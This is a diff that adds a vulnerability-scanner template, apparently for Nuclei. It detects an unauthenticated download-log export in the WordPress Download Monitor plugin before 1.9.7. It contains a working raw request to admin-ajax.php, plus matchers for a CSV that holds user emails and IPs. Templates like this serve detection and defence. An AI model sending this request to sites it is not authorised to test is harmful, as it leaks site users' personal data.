@@ -1,0 +1,29 @@
+id: download-monitor-unauth-log-export
+info:
+  name: Download Monitor < 1.9.7 - Unauthenticated Download Log Export
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - download-monitor
+  - unauth
+  - disclosure
+  - exposure
+requests:
+- raw:
+  - 'GET /wp-admin/admin-ajax.php?action=test&dlm_download_logs=true HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(header, 'attachment; filename=download_log.csv')
+    - contains_all(body, 'Download ID', 'User Email', 'User IP')
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
